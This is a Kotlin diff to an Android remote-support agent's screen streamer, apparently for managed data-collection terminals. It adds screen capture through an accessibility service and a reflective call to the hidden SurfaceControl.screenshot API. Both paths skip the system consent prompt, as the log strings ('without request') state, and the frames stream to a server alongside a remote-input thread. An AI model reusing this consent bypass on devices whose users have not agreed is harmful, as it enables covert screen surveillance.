@@ -4,6 +4,7 @@ import android.app.Activity
 import android.content.Context
 import android.content.Intent
 import android.graphics.Bitmap
+import android.graphics.Rect
 import android.graphics.PixelFormat
 import android.hardware.display.DisplayManager
 import android.hardware.display.VirtualDisplay
@@ -30,6 +31,8 @@ object ScreenStreamer {
     @Volatile private var running = false
     @Volatile private var asking = false
     @Volatile private var declined: String? = null
+    @Volatile private var accessibilityShotFailed = false
+    @Volatile private var systemShotWorks: Boolean? = null
     private var projection: MediaProjection? = null
     private var display: VirtualDisplay? = null
     @Volatile private var reader: ImageReader? = null
@@ -56,10 +59,24 @@ object ScreenStreamer {
         if (declined == id) return
         detachCapture()
         sessionId = id
+        val fps = session.optInt("fps", 4)
+        val width = session.optInt("width", 720)
+        if (accessibilityReady(context)) {
+            openDirect(context, config, id, fps, width, "съёмка через специальные возможности, без запроса") { shotWidth ->
+                AgentAccessibility.instance?.frame(shotWidth)
+            }
+            return
+        }
+        if (systemReady(context)) {
+            openDirect(context, config, id, fps, width, "съёмка системным снимком, без запроса") { shotWidth ->
+                systemBitmap(context, shotWidth)
+            }
+            return
+        }
         val granted = projection
         if (granted != null) {
             AgentTrace.note("screen", "съёмка по уже выданному разрешению")
-            openCapture(context, config, granted, id, session.optInt("fps", 4), session.optInt("width", 720))
+            openCapture(context, config, granted, id, fps, width)
             return
         }
         asking = true
@@ -155,6 +172,123 @@ object ScreenStreamer {
             AgentService.instance?.promoteProjection(false)
         else
             AgentService.instance?.releaseProjection()
+    }
+
+    private fun accessibilityReady(context: Context): Boolean {
+        if (accessibilityShotFailed || Build.VERSION.SDK_INT < 30) return false
+        if (!AgentAccessibility.connected()) {
+            OemInstall.prepare(context)
+            val until = System.currentTimeMillis() + 2500
+            while (!AgentAccessibility.connected() && System.currentTimeMillis() < until) {
+                try {
+                    Thread.sleep(200)
+                } catch (_: InterruptedException) {
+                    return false
+                }
+            }
+        }
+        return AgentAccessibility.connected()
+    }
+
+    private fun systemReady(context: Context): Boolean {
+        systemShotWorks?.let { return it }
+        val probe = systemBitmap(context, 320)
+        val ok = probe != null && probe.width > 8 && probe.height > 8
+        probe?.recycle()
+        systemShotWorks = ok
+        if (ok) AgentTrace.note("screen", "системный снимок доступен без запроса")
+        return ok
+    }
+
+    private fun systemBitmap(context: Context, maxWidth: Int): Bitmap? {
+        return try {
+            val type = Class.forName("android.view.SurfaceControl")
+            val metrics = realMetrics(context)
+            val direct = type.declaredMethods.firstOrNull {
+                it.name == "screenshot" && it.parameterTypes.size == 2 &&
+                    it.parameterTypes[0] == Int::class.javaPrimitiveType &&
+                    it.parameterTypes[1] == Int::class.javaPrimitiveType
+            }
+            direct?.isAccessible = true
+            var bitmap = direct?.invoke(null, metrics.widthPixels, metrics.heightPixels) as? Bitmap
+            if (bitmap == null) {
+                val cropped = type.declaredMethods.firstOrNull {
+                    it.name == "screenshot" && it.parameterTypes.size == 4 &&
+                        it.parameterTypes[0] == Rect::class.java
+                }
+                cropped?.isAccessible = true
+                bitmap = cropped?.invoke(
+                    null,
+                    Rect(0, 0, metrics.widthPixels, metrics.heightPixels),
+                    metrics.widthPixels,
+                    metrics.heightPixels,
+                    0
+                ) as? Bitmap
+            }
+            if (bitmap == null || bitmap.width <= 1) null else scale(bitmap, maxWidth)
+        } catch (_: Exception) {
+            null
+        }
+    }
+
+    private fun scale(source: Bitmap, maxWidth: Int): Bitmap {
+        if (maxWidth <= 0 || source.width <= maxWidth) return source
+        val height = (source.height * (maxWidth.toFloat() / source.width)).toInt().coerceAtLeast(1)
+        val scaled = Bitmap.createScaledBitmap(source, maxWidth, height, true)
+        if (scaled !== source) source.recycle()
+        return scaled
+    }
+
+    private fun openDirect(
+        context: Context,
+        config: AgentConfig,
+        session: String,
+        fps: Int,
+        width: Int,
+        note: String,
+        shot: (Int) -> Bitmap?
+    ) {
+        detachCapture()
+        sessionId = session
+        running = true
+        asking = false
+        AgentTrace.screenPhase = "идёт"
+        AgentTrace.note("screen", note)
+        AgentService.instance?.showLive(true)
+        val accessibility = note.contains("специальные возможности")
+        Thread({
+            val delay = 1000L / fps.coerceIn(1, 8)
+            var misses = 0
+            while (running && sessionId == session) {
+                try {
+                    val bitmap = shot(width)
+                    if (bitmap != null && bitmap.width > 1) {
+                        misses = 0
+                        val bytes = jpeg(bitmap)
+                        if (bytes.size > 32) postFrame(config, session, bytes)
+                    } else {
+                        bitmap?.recycle()
+                        misses++
+                        if (accessibility && misses >= 3) {
+                            accessibilityShotFailed = true
+                            running = false
+                            AgentTrace.screenPhase = "запрос"
+                            AgentTrace.note("screen", "снимок специальных возможностей пустой")
+                            break
+                        }
+                    }
+                } catch (_: Exception) {
+                }
+                try {
+                    Thread.sleep(delay)
+                } catch (_: InterruptedException) {
+                    break
+                }
+            }
+        }, "tsd-screen").start()
+        Thread({
+            inputs(config, session)
+        }, "tsd-input").start()
     }
 
     private fun openCapture(context: Context, config: AgentConfig, granted: MediaProjection, session: String, fps: Int, width: Int) {
@@ -302,6 +436,13 @@ object ScreenStreamer {
         val out = ByteArrayOutputStream()
         cropped.compress(Bitmap.CompressFormat.JPEG, 60, out)
         if (cropped !== bitmap) cropped.recycle()
+        bitmap.recycle()
+        return out.toByteArray()
+    }
+
+    private fun jpeg(bitmap: Bitmap): ByteArray {
+        val out = ByteArrayOutputStream()
+        bitmap.compress(Bitmap.CompressFormat.JPEG, 60, out)
         bitmap.recycle()
         return out.toByteArray()
     }
